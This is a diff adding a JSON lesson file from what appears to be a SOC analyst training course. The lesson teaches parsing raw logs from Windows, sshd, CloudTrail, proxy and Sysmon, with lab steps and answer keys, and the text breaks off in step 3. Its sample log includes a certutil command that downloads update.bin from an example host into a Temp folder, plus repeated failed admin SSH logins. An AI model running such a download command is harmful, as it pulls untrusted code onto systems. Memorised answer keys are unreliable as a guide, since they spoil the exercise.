@@ -1,0 +1,1487 @@
+{
+  "id": "V0-C02",
+  "volume": 0,
+  "n": 2,
+  "tier": "soc100",
+  "week": 1,
+  "title": "Logs Are Just Sentences",
+  "tenant": "CloudTech Solutions",
+  "mentor": "Communications Coach (Collaborative Coach persona)",
+  "source": "V0-C02-Logs-Are-Just-Sentences.md",
+  "read": [
+    {
+      "h": "Cold open",
+      "md": "Here are five lines from five different systems that all say the same thing, *someone logged in*:\n\n```\n4624 An account was successfully logged on ... TargetUserName: j.rashid LogonType: 10\nsshd[8812]: Accepted publickey for deploy from 10.4.2.17 port 55110 ssh2\n{\"eventName\":\"ConsoleLogin\",\"userIdentity\":{\"userName\":\"j.rashid\"},\"responseElements\":{\"ConsoleLogin\":\"Success\"}}\n<134>1 2026-07-29T02:14:07Z fw01 vpn - - user=j.rashid action=tunnel-up src=86.98.x.x\nuserPrincipalName=j.rashid@cloudtech.com resultType=0 appDisplayName=\"Azure Portal\" ipAddress=86.98.x.x\n```\n\nWindows Security, Linux sshd, AWS CloudTrail, a VPN appliance, Entra ID sign-in. Five formats, one grammar. Learn the grammar and no log format will ever intimidate you again."
+    },
+    {
+      "h": "Why this matters",
+      "md": "L1 analysts don't fail because logs are hard. They fail because they read logs as walls of text instead of as sentences with a fixed structure. Every security-relevant event answers the same five questions, and triage is the act of extracting those five answers fast."
+    },
+    {
+      "h": "Concepts",
+      "md": "**The universal schema.** Every event is a sentence:\n\n| Element | Question | Examples |\n|---|---|---|\n| **Timestamp** | When? (and in which timezone?) | `_time`, `@timestamp`, `TimeGenerated` |\n| **Actor** | Who or what did it? | user, service account, process, source IP |\n| **Action** | What was done? | logon, process create, file write, DNS query, deny |\n| **Object** | To what? | target host, file path, registry key, destination IP, mailbox |\n| **Outcome** | Did it succeed? | success/failure, allow/deny, result code |\n\nPlus two context fields that make the sentence meaningful: **source** (which system claims this happened: every source has blind spots and biases) and **identifiers** (event IDs, GUIDs, session IDs that let you join sentences into stories).\n\n**Timestamps deserve paranoia.** UTC vs local, clock drift, ingest lag vs event time. Rule: always establish which field is *event time* and which is *ingest time*; sort timelines on event time; record both timezone forms in tickets (you will meet this again in SOC 101).\n\n**Formats you will meet.** Syslog (RFC 3164/5424), Windows XML/EVTX, JSON (cloud-native everything), key=value (firewalls, proxies), CSV (legacy), CEF/LEEF (SIEM interchange). You never need to memorise them. You need to spot the five elements inside each.\n\n**Normalisation is where meaning goes to die.** SIEMs map raw fields into a common schema (ECS, CIM, OCSF). When the mapping is wrong or partial, your search returns nothing and the event still happened. Task T13.1 in SOC 101 is about exactly that; for now, remember: *the raw log is the ground truth; the normalised field is a convenience.*"
+    },
+    {
+      "h": "Worked example",
+      "md": "Take the firewall line and parse it aloud:\n\n```\n<134>1 2026-07-29T02:14:07Z fw01 vpn - - user=j.rashid action=tunnel-up src=86.98.x.x\n```\n\n- Timestamp: 02:14:07 **UTC** (the `Z`). Local for a Bahrain user: 05:14, early but not absurd.\n- Actor: `j.rashid`, from `86.98.x.x` (a UAE mobile range: is that normal for this user?).\n- Action: VPN tunnel established. Object: the corporate network boundary. Outcome: success (`tunnel-up`).\n- Source: `fw01`. The firewall can attest to the tunnel, but knows nothing about what the account did afterwards. To continue the story you must join on the username and time window in *other* sources.\n\nOne sentence parsed, three follow-up questions generated. That's what good log reading looks like."
+    },
+    {
+      "h": "Common failure modes",
+      "md": "1. Reading logs top-to-bottom like prose instead of extracting the five elements.\n2. Trusting the timestamp without establishing its timezone and whether it is event time or ingest time.\n3. Believing one source can tell the whole story: every source has a blind spot.\n4. Searching normalised fields, getting nothing, and concluding the event didn't happen."
+    },
+    {
+      "h": "Recap",
+      "md": "- Every event answers: when, who, what, to what, and did it work.\n- The raw log is ground truth; normalisation is convenience.\n- Timestamps and timezones cause real wrong verdicts: record UTC and local, always.\n- Identifiers (users, hosts, sessions, IDs) are the join keys that turn sentences into stories.\n\n*Next: Windows in one sitting.*"
+    }
+  ],
+  "task": {
+    "title": "Parse twenty raw log lines and join three into one story",
+    "obj": "Twenty lines from five systems are read as five-element sentences, the three lines that record one activity are joined on keys that hold, and the one timestamp that cannot be trusted is found and corrected.",
+    "owner": "L2 Analyst",
+    "hrs": 1.5,
+    "skill": "Reading raw logs from any system as when, who, what, to what and outcome, and joining sources on shared identifiers.",
+    "card": {
+      "do": "You get twenty raw lines from five CloudTech systems. You will pull the actor, the object, the outcome and the UTC time out of sample lines. Then you will find three lines that describe one activity, test the keys that join them, and catch a time you cannot safely sort.",
+      "read": "Concepts (the universal schema, timestamps, formats, normalisation), the Worked example and the Recap. In the lab: bridge-logs-20.txt, the layout notes, the asset list and the server note.",
+      "deliver": "A parsing table: the elements you pulled out, the joined triplet with its keys, and the corrected time."
+    },
+    "subs": [
+      {
+        "code": "PARSE-TBL",
+        "name": "Parsing table",
+        "fmt": "Platform (automatic)"
+      }
+    ],
+    "krs": [
+      {
+        "t": "Every line's source is named, and actor, object, outcome and UTC time are pulled from sample lines",
+        "steps": [
+          1,
+          2,
+          3,
+          4,
+          5
+        ]
+      },
+      {
+        "t": "Three lines from three sources are joined into one activity on keys that hold",
+        "steps": [
+          6,
+          7
+        ]
+      },
+      {
+        "t": "The timestamp that cannot be trusted is found and converted",
+        "steps": [
+          8,
+          9
+        ]
+      }
+    ],
+    "msg": {
+      "at": 7,
+      "role": "Client Service Desk",
+      "text": "CloudTech service desk here. We searched the SIEM's user field for the account in your three joined lines, 02:00 to 02:30, on the workstation logs. Zero results. So that download never ran on the machine and we can close our side, right? Confirm and I will close the ticket now.",
+      "opt": [
+        "Agreed. No results for that account across the whole window means the download never ran there, so close your side.",
+        "Not yet. Widen the same search to 24 hours and to all users first. If that is still empty, then close it.",
+        "Not yet. An empty search of a mapped field proves little. Check the raw lines for that host and time first."
+      ],
+      "ans": 2,
+      "why": "The chapter says the raw log is the ground truth and the normalised field is a convenience. When the mapping is wrong or partial, the search returns nothing and the event still happened.",
+      "reasons": [
+        "The ticket closes on a search that looked in a mapped field. The raw lines still show the download, so a real event is closed as if it never happened.",
+        "A wider search of the same mapped field has the same blind spot. If the mapping is wrong it returns nothing again, and you close on a bigger empty result.",
+        "The desk keeps the ticket open and you point them to the raw lines, which are the ground truth. The empty search becomes a mapping problem to report, not a verdict."
+      ],
+      "ref": "Concepts"
+    },
+    "converted": true
+  },
+  "lab": {
+    "id": "V0-L2",
+    "title": "Lab 0.2: read twenty raw lines",
+    "brief": "You get 20 raw log lines from five different systems. You will pull out who, what, to what and when, find three lines that describe one activity, and catch a timestamp that cannot be trusted.",
+    "dataset": "Written for the platform: bridge-logs-20.txt, 20 lines in the five formats the chapter names (Windows 4624/4688, sshd, CloudTrail JSON, squid proxy, Sysmon EID 1), CloudTech tenant",
+    "artifact": "A parsing table",
+    "rubric": [
+      [
+        "Correct parsing",
+        60
+      ],
+      [
+        "Triplet found with join logic",
+        25
+      ],
+      [
+        "Timestamp trap",
+        15
+      ]
+    ],
+    "steps": [
+      {
+        "n": 1,
+        "kind": "fill",
+        "t": "Go through all twenty lines once and work out which system wrote each one. Then type how many lines each of the five systems wrote.",
+        "pts": 5,
+        "data": [
+          {
+            "type": "log",
+            "title": "bridge-logs-20.txt",
+            "lines": [
+              "L01 2026-07-29T02:03:41Z CT-WS-0231 Security 4624 An account was successfully logged on. TargetUserName: j.rashid LogonType: 2",
+              "L02 2026-07-29T02:04:55.113245+00:00 build-02 sshd[8812]: Accepted publickey for deploy from 10.4.2.17 port 55110 ssh2",
+              "L03 {\"eventTime\":\"2026-07-29T02:05:30Z\",\"eventSource\":\"signin.amazonaws.com\",\"eventName\":\"ConsoleLogin\",\"userIdentity\":{\"userName\":\"s.nair\"},\"sourceIPAddress\":\"198.51.100.23\",\"responseElements\":{\"ConsoleLogin\":\"Success\"}}",
+              "L04 [29/Jul/2026:02:06:02 +0000] 10.4.7.88 s.nair TCP_MISS/200 GET http://updates.vendor.example/patchlist.xml",
+              "L05 2026-07-29T02:07:19Z CT-FS-02 Security 4624 An account was successfully logged on. TargetUserName: svc-backup LogonType: 3 IpAddress: 10.4.3.20",
+              "L06 2026-07-29T02:08:44.870113+00:00 build-02 sshd[9007]: Failed password for invalid user admin from 192.0.2.77 port 40112 ssh2",
+              "L07 {\"eventTime\":\"2026-07-29T02:09:50Z\",\"eventSource\":\"s3.amazonaws.com\",\"eventName\":\"ListBuckets\",\"userIdentity\":{\"userName\":\"svc-backup\"},\"sourceIPAddress\":\"203.0.113.55\",\"errorCode\":\"AccessDenied\"}",
+              "L08 2026-07-29T02:10:31Z CT-JUMP-01 Security 4688 A new process has been created. SubjectUserName: s.nair NewProcessName: C:\\Windows\\System32\\ipconfig.exe NewProcessId: 0x1400 CreatorProcessId: 0x1188 CommandLine: ipconfig /all",
+              "L09 UtcTime: 2026-07-29 02:10:31.402 EventID: 1 Computer: CT-JUMP-01 User: CLOUDTECH\\s.nair Image: C:\\Windows\\System32\\ipconfig.exe ProcessId: 5120 ParentProcessId: 4488 CommandLine: ipconfig /all",
+              "L10 [29/Jul/2026:02:11:05 +0000] 10.4.7.61 a.mansoor TCP_DENIED/403 GET http://free-games.example/setup.exe",
+              "L11 2026-07-29T02:12:20Z CT-WS-0231 Security 4688 A new process has been created. SubjectUserName: j.rashid NewProcessName: C:\\Windows\\System32\\certutil.exe NewProcessId: 0x1a2c CreatorProcessId: 0xf48 CommandLine: certutil.exe -urlcache -f http://files-cdn.example/update.bin C:\\Users\\j.rashid\\AppData\\Local\\Temp\\update.bin",
+              "L12 UtcTime: 2026-07-29 02:12:20.844 EventID: 1 Computer: CT-WS-0231 User: CLOUDTECH\\j.rashid Image: C:\\Windows\\System32\\certutil.exe ProcessId: 6700 ParentProcessId: 3912 CommandLine: certutil.exe -urlcache -f http://files-cdn.example/update.bin C:\\Users\\j.rashid\\AppData\\Local\\Temp\\update.bin",
+              "L13 [29/Jul/2026:02:12:22 +0000] 10.4.7.52 j.rashid TCP_MISS/200 GET http://files-cdn.example/update.bin",
+              "L14 {\"eventTime\":\"2026-07-29T02:13:47Z\",\"eventSource\":\"signin.amazonaws.com\",\"eventName\":\"ConsoleLogin\",\"userIdentity\":{\"userName\":\"k.thomas\"},\"sourceIPAddress\":\"198.51.100.88\",\"responseElements\":{\"ConsoleLogin\":\"Failure\"}}",
+              "L15 2026-07-29 05:14:31 build-02 sshd[9120]: Accepted publickey for deploy from 10.4.2.17 port 55302 ssh2",
+              "L16 2026-07-29T02:15:03Z CT-JUMP-01 Security 4624 An account was successfully logged on. TargetUserName: a.mansoor LogonType: 10 IpAddress: 10.4.7.61",
+              "L17 UtcTime: 2026-07-29 02:16:09.215 EventID: 1 Computer: CT-FS-02 User: CLOUDTECH\\svc-backup Image: C:\\Windows\\System32\\robocopy.exe ProcessId: 3304 ParentProcessId: 1180 CommandLine: robocopy D:\\Shares E:\\Backup /MIR",
+              "L18 [29/Jul/2026:05:17:26 +0300] 10.4.7.88 s.nair TCP_MISS/200 CONNECT portal.cloudtech.example:443",
+              "L19 2026-07-29T02:18:40.205518+00:00 build-02 sshd[9158]: Failed password for invalid user admin from 192.0.2.77 port 40290 ssh2",
+              "L20 {\"eventTime\":\"2026-07-29T02:19:15Z\",\"eventSource\":\"ec2.amazonaws.com\",\"eventName\":\"DescribeInstances\",\"userIdentity\":{\"userName\":\"svc-backup\"},\"sourceIPAddress\":\"203.0.113.55\"}"
+            ]
+          },
+          {
+            "type": "text",
+            "title": "Layout notes",
+            "md": "- Proxy lines read: time, client IP, user, result code, method, URL.\n- A CloudTrail record with an `errorCode` field means the call failed.\n- Windows event 4624 is a successful logon; 4688 is a process being created. Sysmon event 1 is also a process being created.\n- L18 was written by the Bahrain branch proxy, which logs in local time (+0300). The other proxy lines come from the head-office proxy, which logs UTC."
+          }
+        ],
+        "o": "Done when: every line is assigned to one of the five systems and your five counts add up to twenty.",
+        "help": {
+          "why": "You meet raw lines before any tool tidies them. Knowing which system wrote a line tells you its layout, and that makes every later question faster.",
+          "h1": "Do not read for meaning yet. Look at the shape of each line: how it starts and how its fields are written.",
+          "h3": "Take one system at a time. Find one line you are sure of, note what marks it out (a program name, a bracket, a field name, an event number), then count every line with the same mark. The layout notes say which event numbers belong to which Windows source. Check that your five counts add up to twenty."
+        },
+        "src": [
+          {
+            "k": "read",
+            "sec": "Cold open",
+            "find": "the five example lines and the sentence under them that names the system behind each"
+          },
+          {
+            "k": "data",
+            "block": 0,
+            "find": "the shape of each line, which tells you the system that wrote it"
+          },
+          {
+            "k": "data",
+            "block": 1,
+            "find": "how the events and the proxy lines are described"
+          }
+        ],
+        "fields": [
+          {
+            "label": "Lines written by the Windows Security log",
+            "ans": "5",
+            "accept": [
+              "five",
+              "05"
+            ]
+          },
+          {
+            "label": "Lines written by Linux sshd",
+            "ans": "4",
+            "accept": [
+              "four",
+              "04"
+            ]
+          },
+          {
+            "label": "Lines written by AWS CloudTrail",
+            "ans": "4",
+            "accept": [
+              "four",
+              "04"
+            ]
+          },
+          {
+            "label": "Lines written by the web proxy",
+            "ans": "4",
+            "accept": [
+              "four",
+              "04"
+            ]
+          },
+          {
+            "label": "Lines written by Sysmon",
+            "ans": "3",
+            "accept": [
+              "three",
+              "03"
+            ]
+          }
+        ],
+        "why": "Windows Security wrote lines 1, 5, 8, 11 and 16: each has the word Security and event 4624 or 4688. sshd wrote 2, 6, 15 and 19, the lines with sshd[...] in them. CloudTrail wrote the four JSON records, 3, 7, 14 and 20. The proxy wrote 4, 10, 13 and 18, the lines that open with a time in square brackets. Sysmon wrote 9, 12 and 17, which start with UtcTime and carry EventID: 1. The tempting mistake is to count lines 8 and 11 as Sysmon because 4688 and Sysmon 1 both record a new process: that swaps the first and last counts. Later steps need three different sources for one action, so those two must stay apart.",
+        "how": {
+          "work": "At work, an L1 analyst does this whenever raw lines from several systems land in one export: before reading any of them closely, they sort the lines by the system that wrote them.",
+          "job": "Type how many of the twenty lines each of the five systems wrote.",
+          "cards": [
+            {
+              "k": "do",
+              "x": "You will sort the twenty lines by the system that wrote them and type one count for each system.\nAt the end you know which layout each line follows, so you know where to look in it later."
+            },
+            {
+              "k": "where",
+              "x": "`Read first`, above the answer form, lists every place this step's facts are.\nOpened, it gives one line on what to look for in each place.\nEvery step has one, so look at it before you answer.",
+              "on": "readfirst"
+            },
+            {
+              "k": "where",
+              "x": "In `bridge-logs-20.txt`, ignore what each line means for now.\nLook at how a line starts, whether it is wrapped in curly braces, and which program name, event number or field name it carries.",
+              "on": "data:0"
+            },
+            {
+              "k": "where",
+              "x": "`Layout notes` describe some of the layouts and events in the file.\nRead them in full before you start counting.",
+              "on": "data:1"
+            },
+            {
+              "k": "example",
+              "x": "Invented lines from other systems: 'Sep  2 09:00:01 print-01 cupsd[610]: job 41 queued' and '{\"event\":\"badge\",\"door\":\"B2\"}'.\nThe first names a program with a number in brackets. The second is a record in curly braces with named fields.\nEach shape points to one kind of system, and the same shape means the same system on every line."
+            },
+            {
+              "k": "you",
+              "x": "Pick one system and go down the file noting the L numbers that belong to it, then type its count.\nDo the next system the same way. When all five boxes are filled, add them up.\nIf the total is not twenty, a line is missing or counted twice."
+            },
+            {
+              "k": "check",
+              "x": "Each box is checked on its own and is worth a fifth of the step. A number or the word for it is accepted. Your first answer is final on every step of this task, so add up before you send."
+            }
+          ],
+          "try": {
+            "kind": "fill",
+            "q": "Practise on four short lines from other systems. Type how many lines each of two of them wrote.",
+            "data": {
+              "type": "log",
+              "title": "Practice lines",
+              "lines": [
+                "P1 Sep  2 08:01:10 dhcp-01 dhcpd[311]: DHCPACK on 192.0.2.40",
+                "P2 Sep  2 08:01:44 mail-02 postfix/smtp[4120]: status=sent",
+                "P3 Sep  2 08:02:09 dns-01 named[512]: query lib.example",
+                "P4 Sep  2 08:02:31 mail-02 postfix/smtp[4121]: status=bounced"
+              ]
+            },
+            "fields": [
+              {
+                "label": "Lines written by the mail server",
+                "key": "2",
+                "also": [
+                  "two",
+                  "02"
+                ]
+              },
+              {
+                "label": "Lines written by the name server",
+                "key": "1",
+                "also": [
+                  "one",
+                  "01"
+                ]
+              }
+            ],
+            "yes": "P2 and P4 name mail-02 and the program postfix. P3 is the only line from dns-01 and the program named. P1 comes from the address server, so it counts for neither box.",
+            "no": "Look at the host name and the program each line names. Put the lines that share both together, then count the group each box asks about."
+          }
+        }
+      },
+      {
+        "n": 2,
+        "kind": "fill",
+        "t": "Type the user name that did each of these things.",
+        "pts": 15,
+        "data": [
+          {
+            "type": "log",
+            "title": "bridge-logs-20.txt",
+            "lines": [
+              "L01 2026-07-29T02:03:41Z CT-WS-0231 Security 4624 An account was successfully logged on. TargetUserName: j.rashid LogonType: 2",
+              "L02 2026-07-29T02:04:55.113245+00:00 build-02 sshd[8812]: Accepted publickey for deploy from 10.4.2.17 port 55110 ssh2",
+              "L03 {\"eventTime\":\"2026-07-29T02:05:30Z\",\"eventSource\":\"signin.amazonaws.com\",\"eventName\":\"ConsoleLogin\",\"userIdentity\":{\"userName\":\"s.nair\"},\"sourceIPAddress\":\"198.51.100.23\",\"responseElements\":{\"ConsoleLogin\":\"Success\"}}",
+              "L04 [29/Jul/2026:02:06:02 +0000] 10.4.7.88 s.nair TCP_MISS/200 GET http://updates.vendor.example/patchlist.xml",
+              "L05 2026-07-29T02:07:19Z CT-FS-02 Security 4624 An account was successfully logged on. TargetUserName: svc-backup LogonType: 3 IpAddress: 10.4.3.20",
+              "L06 2026-07-29T02:08:44.870113+00:00 build-02 sshd[9007]: Failed password for invalid user admin from 192.0.2.77 port 40112 ssh2",
+              "L07 {\"eventTime\":\"2026-07-29T02:09:50Z\",\"eventSource\":\"s3.amazonaws.com\",\"eventName\":\"ListBuckets\",\"userIdentity\":{\"userName\":\"svc-backup\"},\"sourceIPAddress\":\"203.0.113.55\",\"errorCode\":\"AccessDenied\"}",
+              "L08 2026-07-29T02:10:31Z CT-JUMP-01 Security 4688 A new process has been created. SubjectUserName: s.nair NewProcessName: C:\\Windows\\System32\\ipconfig.exe NewProcessId: 0x1400 CreatorProcessId: 0x1188 CommandLine: ipconfig /all",
+              "L09 UtcTime: 2026-07-29 02:10:31.402 EventID: 1 Computer: CT-JUMP-01 User: CLOUDTECH\\s.nair Image: C:\\Windows\\System32\\ipconfig.exe ProcessId: 5120 ParentProcessId: 4488 CommandLine: ipconfig /all",
+              "L10 [29/Jul/2026:02:11:05 +0000] 10.4.7.61 a.mansoor TCP_DENIED/403 GET http://free-games.example/setup.exe",
+              "L11 2026-07-29T02:12:20Z CT-WS-0231 Security 4688 A new process has been created. SubjectUserName: j.rashid NewProcessName: C:\\Windows\\System32\\certutil.exe NewProcessId: 0x1a2c CreatorProcessId: 0xf48 CommandLine: certutil.exe -urlcache -f http://files-cdn.example/update.bin C:\\Users\\j.rashid\\AppData\\Local\\Temp\\update.bin",
+              "L12 UtcTime: 2026-07-29 02:12:20.844 EventID: 1 Computer: CT-WS-0231 User: CLOUDTECH\\j.rashid Image: C:\\Windows\\System32\\certutil.exe ProcessId: 6700 ParentProcessId: 3912 CommandLine: certutil.exe -urlcache -f http://files-cdn.example/update.bin C:\\Users\\j.rashid\\AppData\\Local\\Temp\\update.bin",
+              "L13 [29/Jul/2026:02:12:22 +0000] 10.4.7.52 j.rashid TCP_MISS/200 GET http://files-cdn.example/update.bin",
+              "L14 {\"eventTime\":\"2026-07-29T02:13:47Z\",\"eventSource\":\"signin.amazonaws.com\",\"eventName\":\"ConsoleLogin\",\"userIdentity\":{\"userName\":\"k.thomas\"},\"sourceIPAddress\":\"198.51.100.88\",\"responseElements\":{\"ConsoleLogin\":\"Failure\"}}",
+              "L15 2026-07-29 05:14:31 build-02 sshd[9120]: Accepted publickey for deploy from 10.4.2.17 port 55302 ssh2",
+              "L16 2026-07-29T02:15:03Z CT-JUMP-01 Security 4624 An account was successfully logged on. TargetUserName: a.mansoor LogonType: 10 IpAddress: 10.4.7.61",
+              "L17 UtcTime: 2026-07-29 02:16:09.215 EventID: 1 Computer: CT-FS-02 User: CLOUDTECH\\svc-backup Image: C:\\Windows\\System32\\robocopy.exe ProcessId: 3304 ParentProcessId: 1180 CommandLine: robocopy D:\\Shares E:\\Backup /MIR",
+              "L18 [29/Jul/2026:05:17:26 +0300] 10.4.7.88 s.nair TCP_MISS/200 CONNECT portal.cloudtech.example:443",
+              "L19 2026-07-29T02:18:40.205518+00:00 build-02 sshd[9158]: Failed password for invalid user admin from 192.0.2.77 port 40290 ssh2",
+              "L20 {\"eventTime\":\"2026-07-29T02:19:15Z\",\"eventSource\":\"ec2.amazonaws.com\",\"eventName\":\"DescribeInstances\",\"userIdentity\":{\"userName\":\"svc-backup\"},\"sourceIPAddress\":\"203.0.113.55\"}"
+            ]
+          },
+          {
+            "type": "text",
+            "title": "Layout notes",
+            "md": "- Proxy lines read: time, client IP, user, result code, method, URL.\n- A CloudTrail record with an `errorCode` field means the call failed.\n- Windows event 4624 is a successful logon; 4688 is a process being created. Sysmon event 1 is also a process being created.\n- L18 was written by the Bahrain branch proxy, which logs in local time (+0300). The other proxy lines come from the head-office proxy, which logs UTC."
+          }
+        ],
+        "fields": [
+          {
+            "label": "Line 1: user",
+            "ans": "j.rashid"
+          },
+          {
+            "label": "Line 2: user",
+            "ans": "deploy"
+          },
+          {
+            "label": "Line 7: user",
+            "ans": "svc-backup"
+          },
+          {
+            "label": "Line 9: user",
+            "ans": "s.nair",
+            "accept": [
+              "CLOUDTECH\\s.nair"
+            ]
+          },
+          {
+            "label": "Line 10: user",
+            "ans": "a.mansoor"
+          }
+        ],
+        "why": "The actor sits in a different field in each format: TargetUserName in the Windows logon, the word after 'for' in sshd, userIdentity.userName in CloudTrail, User in Sysmon and the third column in the proxy line. Sysmon adds the domain (CLOUDTECH\\), which is not part of the name. In line 2 the word after 'Accepted' is the login method, not the account, and 10.4.2.17 is where the login came from.",
+        "o": "Done when: each of the five lines has its actor typed as a bare account name.",
+        "help": {
+          "why": "The actor is the first thing triage needs. Each system stores it under a different field name, so you find it by its role in the sentence, not by its label.",
+          "h1": "The actor is who or what did the action. It is not always the first name-like thing in the line.",
+          "h3": "Work out which system wrote the line. Then find where that format keeps the account: a named field, a word after a fixed keyword, a nested value or a fixed column. Type only the account name, without any domain in front of it."
+        },
+        "src": [
+          {
+            "k": "read",
+            "sec": "Cold open",
+            "find": "five lines that say the same thing, and where the account sits in each"
+          },
+          {
+            "k": "read",
+            "sec": "Concepts",
+            "find": "the Actor row of the schema table"
+          },
+          {
+            "k": "data",
+            "block": 1,
+            "find": "how the layouts are described"
+          }
+        ],
+        "how": {
+          "work": "At work, an L1 analyst does this on every alert and every raw line they open: name the account that acted, because the user is the first thing a ticket and a search need.",
+          "job": "Type the bare account name of the actor in each of five lines.",
+          "cards": [
+            {
+              "k": "do",
+              "x": "You will find the actor in five lines from five different systems and type each as a bare account name.\nAt the end you can find who did it in any of these layouts."
+            },
+            {
+              "k": "where",
+              "x": "In `bridge-logs-20.txt`, read the five lines the boxes name.\nFirst decide which system wrote each one, then find where that layout keeps the account.",
+              "on": "data:0"
+            },
+            {
+              "k": "where",
+              "x": "The `Cold open` section prints one line from each of five systems.\nRead all five before you go to the log.",
+              "on": "reading:Cold open"
+            },
+            {
+              "k": "example",
+              "x": "Invented database audit line: '2026-09-02T10:02:11Z db-02 audit: login result=1 client=203.0.113.9 db_user=h.moss app=reports'.\nThe account is the value of the field named db_user: h.moss.\nAnother system would label the same thing differently, so find it by its role: who did it."
+            },
+            {
+              "k": "you",
+              "x": "Work the boxes top to bottom: find the line by its L number and name the system that wrote it.\nGo to the place that layout keeps the account.\nCopy only the account name, without anything that wraps it."
+            }
+          ],
+          "try": {
+            "kind": "fill",
+            "q": "Practise on two lines from other systems. Type the bare account name of the actor in each.",
+            "data": {
+              "type": "log",
+              "title": "Practice lines",
+              "lines": [
+                "P1 2026-09-02T08:12:40Z jump-03 sudo: m.fraser : TTY=pts/0 ; PWD=/home/m.fraser ; USER=root ; COMMAND=/usr/bin/cat /etc/hosts",
+                "P2 2026-09-02T08:14:09Z userPrincipalName=t.okoye@library.example resultType=0 appDisplayName=\"Portal\" ipAddress=203.0.113.14"
+              ]
+            },
+            "fields": [
+              {
+                "label": "Line P1: account that ran the command",
+                "key": "m.fraser",
+                "also": [
+                  "user m.fraser",
+                  "m.fraser."
+                ]
+              },
+              {
+                "label": "Line P2: account that signed in",
+                "key": "t.okoye",
+                "also": [
+                  "t.okoye@library.example"
+                ]
+              }
+            ],
+            "yes": "In the sudo line the actor is the name that follows the colon, m.fraser. USER=root is the account the command ran as. In the Entra ID line the account is the part of the address before the @.",
+            "no": "Ask who did the thing, not what it ran as or where it came from. In the first line, find the name that starts the command. In the second, remove the part of the address after the @."
+          }
+        }
+      },
+      {
+        "n": 3,
+        "kind": "fill",
+        "t": "Type the object of each line: what the actor acted on.",
+        "pts": 15,
+        "data": [
+          {
+            "type": "log",
+            "title": "bridge-logs-20.txt",
+            "lines": [
+              "L01 2026-07-29T02:03:41Z CT-WS-0231 Security 4624 An account was successfully logged on. TargetUserName: j.rashid LogonType: 2",
+              "L02 2026-07-29T02:04:55.113245+00:00 build-02 sshd[8812]: Accepted publickey for deploy from 10.4.2.17 port 55110 ssh2",
+              "L03 {\"eventTime\":\"2026-07-29T02:05:30Z\",\"eventSource\":\"signin.amazonaws.com\",\"eventName\":\"ConsoleLogin\",\"userIdentity\":{\"userName\":\"s.nair\"},\"sourceIPAddress\":\"198.51.100.23\",\"responseElements\":{\"ConsoleLogin\":\"Success\"}}",
+              "L04 [29/Jul/2026:02:06:02 +0000] 10.4.7.88 s.nair TCP_MISS/200 GET http://updates.vendor.example/patchlist.xml",
+              "L05 2026-07-29T02:07:19Z CT-FS-02 Security 4624 An account was successfully logged on. TargetUserName: svc-backup LogonType: 3 IpAddress: 10.4.3.20",
+              "L06 2026-07-29T02:08:44.870113+00:00 build-02 sshd[9007]: Failed password for invalid user admin from 192.0.2.77 port 40112 ssh2",
+              "L07 {\"eventTime\":\"2026-07-29T02:09:50Z\",\"eventSource\":\"s3.amazonaws.com\",\"eventName\":\"ListBuckets\",\"userIdentity\":{\"userName\":\"svc-backup\"},\"sourceIPAddress\":\"203.0.113.55\",\"errorCode\":\"AccessDenied\"}",
+              "L08 2026-07-29T02:10:31Z CT-JUMP-01 Security 4688 A new process has been created. SubjectUserName: s.nair NewProcessName: C:\\Windows\\System32\\ipconfig.exe NewProcessId: 0x1400 CreatorProcessId: 0x1188 CommandLine: ipconfig /all",
+              "L09 UtcTime: 2026-07-29 02:10:31.402 EventID: 1 Computer: CT-JUMP-01 User: CLOUDTECH\\s.nair Image: C:\\Windows\\System32\\ipconfig.exe ProcessId: 5120 ParentProcessId: 4488 CommandLine: ipconfig /all",
+              "L10 [29/Jul/2026:02:11:05 +0000] 10.4.7.61 a.mansoor TCP_DENIED/403 GET http://free-games.example/setup.exe",
+              "L11 2026-07-29T02:12:20Z CT-WS-0231 Security 4688 A new process has been created. SubjectUserName: j.rashid NewProcessName: C:\\Windows\\System32\\certutil.exe NewProcessId: 0x1a2c CreatorProcessId: 0xf48 CommandLine: certutil.exe -urlcache -f http://files-cdn.example/update.bin C:\\Users\\j.rashid\\AppData\\Local\\Temp\\update.bin",
+              "L12 UtcTime: 2026-07-29 02:12:20.844 EventID: 1 Computer: CT-WS-0231 User: CLOUDTECH\\j.rashid Image: C:\\Windows\\System32\\certutil.exe ProcessId: 6700 ParentProcessId: 3912 CommandLine: certutil.exe -urlcache -f http://files-cdn.example/update.bin C:\\Users\\j.rashid\\AppData\\Local\\Temp\\update.bin",
+              "L13 [29/Jul/2026:02:12:22 +0000] 10.4.7.52 j.rashid TCP_MISS/200 GET http://files-cdn.example/update.bin",
+              "L14 {\"eventTime\":\"2026-07-29T02:13:47Z\",\"eventSource\":\"signin.amazonaws.com\",\"eventName\":\"ConsoleLogin\",\"userIdentity\":{\"userName\":\"k.thomas\"},\"sourceIPAddress\":\"198.51.100.88\",\"responseElements\":{\"ConsoleLogin\":\"Failure\"}}",
+              "L15 2026-07-29 05:14:31 build-02 sshd[9120]: Accepted publickey for deploy from 10.4.2.17 port 55302 ssh2",
+              "L16 2026-07-29T02:15:03Z CT-JUMP-01 Security 4624 An account was successfully logged on. TargetUserName: a.mansoor LogonType: 10 IpAddress: 10.4.7.61",
+              "L17 UtcTime: 2026-07-29 02:16:09.215 EventID: 1 Computer: CT-FS-02 User: CLOUDTECH\\svc-backup Image: C:\\Windows\\System32\\robocopy.exe ProcessId: 3304 ParentProcessId: 1180 CommandLine: robocopy D:\\Shares E:\\Backup /MIR",
+              "L18 [29/Jul/2026:05:17:26 +0300] 10.4.7.88 s.nair TCP_MISS/200 CONNECT portal.cloudtech.example:443",
+              "L19 2026-07-29T02:18:40.205518+00:00 build-02 sshd[9158]: Failed password for invalid user admin from 192.0.2.77 port 40290 ssh2",
+              "L20 {\"eventTime\":\"2026-07-29T02:19:15Z\",\"eventSource\":\"ec2.amazonaws.com\",\"eventName\":\"DescribeInstances\",\"userIdentity\":{\"userName\":\"svc-backup\"},\"sourceIPAddress\":\"203.0.113.55\"}"
+            ]
+          },
+          {
+            "type": "text",
+            "title": "Layout notes",
+            "md": "- Proxy lines read: time, client IP, user, result code, method, URL.\n- A CloudTrail record with an `errorCode` field means the call failed.\n- Windows event 4624 is a successful logon; 4688 is a process being created. Sysmon event 1 is also a process being created.\n- L18 was written by the Bahrain branch proxy, which logs in local time (+0300). The other proxy lines come from the head-office proxy, which logs UTC."
+          }
+        ],
+        "fields": [
+          {
+            "label": "Line 1: host logged on to",
+            "ans": "CT-WS-0231"
+          },
+          {
+            "label": "Line 5: host logged on to",
+            "ans": "CT-FS-02"
+          },
+          {
+            "label": "Line 10: site requested",
